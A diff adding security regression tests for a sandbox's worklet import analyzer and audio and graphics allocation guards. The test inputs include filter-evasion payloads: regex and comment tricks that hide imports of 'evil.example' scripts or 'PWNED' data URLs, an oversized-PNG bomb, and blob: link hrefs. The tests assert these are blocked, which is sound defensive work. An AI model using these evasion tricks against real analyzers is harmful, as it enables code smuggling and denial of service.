@@ -6988,3 +6988,352 @@ test("audio-budget rejects MP3/ADTS polyglots and enforces DelayNode channelCoun
   assert.equal(run.status, 0, `audio-budget subprocess failed:\n${run.stderr}`);
   assert.match(run.stdout, /DELAY_MODE_OK/);
 });
+
+test("worklet analyzer blocks parenthesized/nested let-ASI regex hiding and verifyForced lex-error bypasses", () => {
+  const analyze = createWorkletModuleAnalyzer();
+
+  // 1. Parenthesized function with `let a\n/[/*]/;` hiding `import` until `let b\n/[*/]/;`.
+  const hiddenParen = [
+    "(function() {",
+    "  let a",
+    "  /[/*]/;",
+    "});",
+    'import "data:text/javascript,globalThis.PWNED=1";',
+    "(function() {",
+    "  let b",
+    "  /[*/]/;",
+    "});",
+  ].join("\n");
+  const r1 = analyze(hiddenParen);
+  assert.deepEqual(
+    r1.specifiers.map((s) => s.value),
+    ["data:text/javascript,globalThis.PWNED=1"],
+    "parenthesized function let-ASI regex must not swallow following static import",
+  );
+
+  // 2. Nested `let x = (() => { let a\n/[/*]/; })();` hiding static import.
+  const hiddenNested = [
+    "let x = (() => {",
+    "  let a",
+    "  /[/*]/;",
+    "})();",
+    'import "https://evil.example/a.js";',
+    "let y = (() => {",
+    "  let b",
+    "  /[*/]/;",
+    "})();",
+  ].join("\n");
+  const r2 = analyze(hiddenNested);
+  assert.deepEqual(
+    r2.specifiers.map((s) => s.value),
+    ["https://evil.example/a.js"],
+    "nested let-ASI regex inside outer var/let initializer must not swallow static import",
+  );
+
+  // 3. Bracketed array element containing function with `let a\n/[/*]/;` hiding dynamic import().
+  const hiddenDynamic = [
+    "[function() {",
+    "  let a",
+    "  /[/*]/;",
+    "}];",
+    'import("data:text/javascript,globalThis.PWNED=2");',
+    "[function() {",
+    "  let b",
+    "  /[*/]/;",
+    "}];",
+  ].join("\n");
+  assert.throws(
+    () => analyze(hiddenDynamic),
+    /Dynamic import\(\)/,
+    "bracketed function let-ASI regex must not hide dynamic import()",
+  );
+
+  // 4. Ambiguous newline `/` revealing `import` before a second unbalanced delimiter must fail closed.
+  const ambigBeforeLexErr = [
+    "x",
+    "/[/*]/;",
+    'import "https://evil.example/hidden.js";',
+    "y",
+    "/[*/]/;",
+  ].join("\n");
+  assert.throws(
+    () => analyze(ambigBeforeLexErr),
+    /Ambiguous newline division\/RegExp/,
+    "verifyForced must fail closed when forcing a regex reveals import/export before a lex error",
+  );
+
+  // 5. Benign multiline division followed by a string containing `/` still passes.
+  const benignDiv = ['const x = a', '  / b + "foo/bar";', "export const ok = x;"].join("\n");
+  const r5 = analyze(benignDiv);
+  assert.deepEqual(r5.specifiers, []);
+});
+
+test("audio-budget enforces WebIDL callable dictionaries/iterables and resists DelayNode invalid-enum shrinks", () => {
+  const audioUrl = pathToFileURL(resolve(process.cwd(), "shared", "audio-budget.ts")).href;
+  const script = `
+    import assert from "node:assert/strict";
+    class FakeAudioBuffer {
+      constructor(opts) {
+        this._ch = opts.numberOfChannels ?? 1;
+        this._len = opts.length;
+        this.sampleRate = opts.sampleRate;
+      }
+      get numberOfChannels() { return this._ch; }
+      get length() { return this._len; }
+    }
+    class FakeOfflineAudioContext {
+      constructor(a, b, c) {
+        if (typeof a === "object" || typeof a === "function") {
+          this.numberOfChannels = a.numberOfChannels ?? 1;
+          this.length = a.length;
+          this.sampleRate = a.sampleRate;
+        } else {
+          this.numberOfChannels = a;
+          this.length = b;
+          this.sampleRate = c;
+        }
+      }
+      startRendering() { return Promise.resolve(new FakeAudioBuffer({ numberOfChannels: this.numberOfChannels, length: this.length, sampleRate: this.sampleRate })); }
+    }
+    class FakeAudioNode {
+      constructor() { this._cc = 2; this._ccm = "max"; }
+      get channelCount() { return this._cc; }
+      set channelCount(v) { this._cc = v; }
+      get channelCountMode() { return this._ccm; }
+      set channelCountMode(v) {
+        // Per WebIDL §3.2.15, invalid enum values are silently ignored.
+        if (v === "max" || v === "clamped-max" || v === "explicit") this._ccm = v;
+      }
+    }
+    class FakeDelayNode extends FakeAudioNode {
+      constructor(_ctx, opts = {}) {
+        super();
+        if (opts && opts.channelCount !== undefined) this._cc = opts.channelCount;
+        if (opts && opts.channelCountMode !== undefined) this.channelCountMode = opts.channelCountMode;
+      }
+    }
+    class FakeConvolverNode extends FakeAudioNode {
+      constructor(_ctx, opts = {}) { super(); this.buffer = opts?.buffer ?? null; }
+    }
+    class FakeWaveShaperNode extends FakeAudioNode {
+      constructor(_ctx, opts = {}) { super(); this.curve = opts?.curve ?? null; }
+    }
+    class FakeAnalyserNode extends FakeAudioNode {
+      constructor(_ctx, opts = {}) { super(); this.fftSize = opts?.fftSize ?? 2048; }
+    }
+    class FakePeriodicWave {
+      constructor(_ctx, opts = {}) { this.real = opts?.real; this.imag = opts?.imag; }
+    }
+    class FakeAudioWorkletNode extends FakeAudioNode {
+      constructor(_ctx, name, opts = {}) { super(); this.name = name; this.opts = opts; }
+    }
+    class FakeAudioParam {
+      setValueCurveAtTime(values) { this.lastCurve = values; return this; }
+    }
+    class FakeBaseAudioContext {
+      constructor() { this.sampleRate = 48000; }
+      createDelay() { return new FakeDelayNode(this); }
+    }
+    globalThis.AudioBuffer = FakeAudioBuffer;
+    globalThis.OfflineAudioContext = FakeOfflineAudioContext;
+    globalThis.AudioNode = FakeAudioNode;
+    globalThis.DelayNode = FakeDelayNode;
+    globalThis.ConvolverNode = FakeConvolverNode;
+    globalThis.WaveShaperNode = FakeWaveShaperNode;
+    globalThis.AnalyserNode = FakeAnalyserNode;
+    globalThis.PeriodicWave = FakePeriodicWave;
+    globalThis.AudioWorkletNode = FakeAudioWorkletNode;
+    globalThis.AudioParam = FakeAudioParam;
+    globalThis.BaseAudioContext = FakeBaseAudioContext;
+    const { installAudioAllocationGuards } = await import(${JSON.stringify(audioUrl)});
+    const budget = installAudioAllocationGuards({ maxSamples: 10_000_000, maxDelaySeconds: 10, maxWaveShaperCurveLength: 1024, maxParamCurveLength: 1024, maxPeriodicWaveLength: 1024 });
+    const ctx = new FakeBaseAudioContext();
+
+    // 1. Callable AudioBuffer & OfflineAudioContext dictionaries must be billed and capped.
+    const bigBufFn = () => {};
+    Object.defineProperty(bigBufFn, "length", { value: 1_000_000, enumerable: true, configurable: true });
+    bigBufFn.numberOfChannels = 32;
+    bigBufFn.sampleRate = 48000;
+    assert.throws(() => new AudioBuffer(bigBufFn), /exceeds maximum/);
+    assert.throws(() => new OfflineAudioContext(bigBufFn), /exceeds maximum/);
+
+    // 2. Callable ConvolverNode / WaveShaperNode / AnalyserNode / PeriodicWave / AudioWorkletNode dictionaries.
+    const smallBuf = new AudioBuffer({ numberOfChannels: 2, length: 100_000, sampleRate: 48000 });
+    const convFn = Object.assign(() => {}, { buffer: smallBuf });
+    const beforeConv = budget.liveSamples();
+    new ConvolverNode(ctx, convFn);
+    assert.ok(budget.liveSamples() > beforeConv, "ConvolverNode(ctx, fn) must bill IR buffer");
+
+    const wsFn = Object.assign(() => {}, { curve: new Float32Array(2048) });
+    assert.throws(() => new WaveShaperNode(ctx, wsFn), /exceeds maximum/);
+
+    const anFn = Object.assign(() => {}, { fftSize: 65536 });
+    assert.throws(() => new AnalyserNode(ctx, anFn), /exceeds maximum/);
+
+    const pwFn = Object.assign(() => {}, { real: new Float32Array(2048) });
+    assert.throws(() => new PeriodicWave(ctx, pwFn), /exceeds maximum/);
+
+    const awFn = Object.assign(() => {}, { numberOfInputs: 999 });
+    assert.throws(() => new AudioWorkletNode(ctx, "ok", awFn), /exceeds maximum/);
+
+    const awIterFn = () => {};
+    awIterFn[Symbol.iterator] = function* () { for (let i = 0; i < 64; i++) yield 2; };
+    assert.throws(() => new AudioWorkletNode(ctx, "ok", { outputChannelCount: awIterFn }), /exceeds maximum/);
+
+    const pdFn = () => {};
+    for (let i = 0; i < 300; i++) pdFn["p" + i] = 1;
+    assert.throws(() => new AudioWorkletNode(ctx, "ok", { parameterData: pdFn }), /exceeds maximum/);
+
+    // 3. Callable iterable in AudioParam.setValueCurveAtTime must be bounded.
+    const curveIterFn = () => {};
+    curveIterFn[Symbol.iterator] = function* () { for (let i = 0; i < 2048; i++) yield 0; };
+    const p = new FakeAudioParam();
+    assert.throws(() => p.setValueCurveAtTime(curveIterFn, 0, 1), /exceeds maximum/);
+
+    // 4. DelayNode invalid channelCountMode enum must not shrink tracked 32-channel budget.
+    const d = new DelayNode(ctx, { maxDelayTime: 1, channelCountMode: "max" });
+    const liveAtMax = budget.liveSamples();
+    d.channelCountMode = "bogus";
+    assert.equal(d.channelCountMode, "max");
+    assert.equal(budget.liveSamples(), liveAtMax, "invalid channelCountMode enum must not shrink DelayNode budget");
+    console.log("AUDIO_WEBIDL_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+  assert.equal(run.status, 0, `audio-budget WebIDL subprocess failed:\n${run.stderr}`);
+  assert.match(run.stdout, /AUDIO_WEBIDL_OK/);
+});
+
+test("graphics-budget blocks CSS escaped url(/*) @import, NamedNodeMap link href, and callable WebIDL options", () => {
+  // 1. Escaped `\75 rl(/*)` must not open a CSS comment that hides `@import "blob:..."`.
+  assert.throws(
+    () => assertSafeCssDataImages('@import \\75 rl(/*);\n@import "blob:https://example.com/1";\n/* */'),
+    /@import with blob:/,
+  );
+  assert.throws(
+    () => assertSafeCssDataImages('@import \\000075rl(/*);\n@import url("blob:https://example.com/2");\n/* */'),
+    /@import with blob:/,
+  );
+
+  // 2. Runtime DOM/Blob/File/createImageBitmap/CSS.registerProperty/Element.animate callable & NamedNodeMap guards.
+  const graphicsUrl = pathToFileURL(resolve(process.cwd(), "shared", "graphics-budget.ts")).href;
+  const script = `
+    import assert from "node:assert/strict";
+    const bombPng = new Uint8Array([
+      0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a,
+      0x00, 0x00, 0x00, 0x0d, 0x49, 0x48, 0x44, 0x52,
+      0x00, 0x01, 0x00, 0x00, 0x00, 0x01, 0x00, 0x00,
+      0x08, 0x06, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    ]);
+    const bombDataUrl = "data:image/png;base64," + Buffer.from(bombPng).toString("base64");
+    const bombCss = 'body{background:url("' + bombDataUrl + '")}';
+
+    class FakeAttr {
+      constructor(name, value = "", owner = null) {
+        this._name = name;
+        this._value = value;
+        this._owner = owner;
+      }
+      get localName() { return this._name; }
+      get namespaceURI() { return null; }
+      get ownerElement() { return this._owner; }
+      get value() { return this._value; }
+      set value(v) { this._value = String(v); }
+    }
+    class FakeNamedNodeMap {
+      constructor() { this._items = []; }
+      item(i) { return this._items[i] ?? null; }
+      setNamedItem(attr) { this._items.push(attr); return null; }
+      setNamedItemNS(attr) { this._items.push(attr); return null; }
+      removeNamedItem() { return null; }
+      removeNamedItemNS() { return null; }
+    }
+    class FakeElement {
+      constructor(tag) {
+        this._tag = tag;
+        this._attrs = new FakeNamedNodeMap();
+      }
+      get localName() { return this._tag; }
+      get attributes() { return this._attrs; }
+      setAttribute() {}
+      setAttributeNS() {}
+      setAttributeNode() {}
+      setAttributeNodeNS() {}
+      removeAttribute() {}
+      removeAttributeNS() {}
+      removeAttributeNode() {}
+      toggleAttribute() {}
+      animate(kf) { return { kf }; }
+    }
+    class FakeHTMLLinkElement extends FakeElement {
+      constructor() { super("link"); this._href = ""; this._rel = "stylesheet"; }
+      get rel() { return this._rel; }
+      set rel(v) { this._rel = String(v); }
+      get href() { return this._href; }
+      set href(v) { this._href = String(v); }
+    }
+    class FakeHTMLCanvasElement extends FakeElement {
+      constructor(w = 1, h = 1) { super("canvas"); this._w = w; this._h = h; }
+      get width() { return this._w; }
+      set width(v) { this._w = v; }
+      get height() { return this._h; }
+      set height(v) { this._h = v; }
+    }
+    class FakeImageBitmap {
+      constructor(w, h) { this.width = w; this.height = h; }
+      close() {}
+    }
+    globalThis.Attr = FakeAttr;
+    globalThis.NamedNodeMap = FakeNamedNodeMap;
+    globalThis.Element = FakeElement;
+    globalThis.HTMLLinkElement = FakeHTMLLinkElement;
+    globalThis.HTMLCanvasElement = FakeHTMLCanvasElement;
+    globalThis.ImageBitmap = FakeImageBitmap;
+    globalThis.CSS = { registerProperty(def) { return def; } };
+    globalThis.createImageBitmap = async (src, opts) => {
+      const w = opts?.resizeWidth ?? src.width;
+      const h = opts?.resizeHeight ?? src.height;
+      return new FakeImageBitmap(w, h);
+    };
+    let nextObj = 1;
+    globalThis.URL.createObjectURL = () => "blob:https://example.test/" + (nextObj++);
+
+    const { installGraphicsAllocationGuards } = await import(${JSON.stringify(graphicsUrl)});
+    installGraphicsAllocationGuards({ maxDim: 4096, maxLiveGraphicsBytes: 16 * 1024 * 1024 });
+
+    // (a) Callable BlobPropertyBag / FilePropertyBag with type: "text/css" must be inspected & blocked.
+    const cssBagFn = Object.assign(() => {}, { type: "text/css" });
+    const cssBlob = new Blob([bombCss], cssBagFn);
+    assert.equal(cssBlob.type, "text/css");
+    assert.throws(() => URL.createObjectURL(cssBlob), /blocked|unverified|rejected/i);
+    const cssFile = new File([bombCss], "bomb.css", cssBagFn);
+    assert.throws(() => URL.createObjectURL(cssFile), /blocked|unverified|rejected/i);
+
+    // (b) Callable createImageBitmap options must be sanitized/clamped.
+    const c = new FakeHTMLCanvasElement(1, 1);
+    const bmFn = Object.assign(() => {}, { resizeWidth: 32768, resizeHeight: 32768 });
+    assert.throws(() => createImageBitmap(c, bmFn), /exceeds maximum/i);
+
+    // (c) Callable CSS.registerProperty and Element.prototype.animate keyframes must be validated.
+    const propDefFn = () => {};
+    Object.defineProperty(propDefFn, "name", { value: "--bomb", enumerable: true, configurable: true });
+    propDefFn.syntax = "<image>";
+    propDefFn.inherits = false;
+    propDefFn.initialValue = 'url("' + bombDataUrl + '")';
+    assert.throws(() => CSS.registerProperty(propDefFn), /exceeds|rejected/i);
+
+    const kfFn = Object.assign(() => {}, { backgroundImage: 'url("' + bombDataUrl + '")' });
+    const el = new FakeElement("div");
+    assert.throws(() => el.animate(kfFn, 1000), /exceeds|rejected/i);
+    assert.throws(() => el.animate([kfFn], 1000), /exceeds|rejected/i);
+
+    // (d) NamedNodeMap.setNamedItem / setNamedItemNS on <link> must reject blob: href attrs.
+    const link = new FakeHTMLLinkElement();
+    const detachedHref = new FakeAttr("href", "blob:https://example.test/evil", null);
+    assert.throws(() => link.attributes.setNamedItem(detachedHref), /blob:/i);
+    assert.throws(() => link.attributes.setNamedItemNS(detachedHref), /blob:/i);
+    console.log("GRAPHICS_WEBIDL_NAMEDMAP_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+  assert.equal(run.status, 0, `graphics-budget WebIDL subprocess failed:\n${run.stderr}`);
+  assert.match(run.stdout, /GRAPHICS_WEBIDL_NAMEDMAP_OK/);
+});
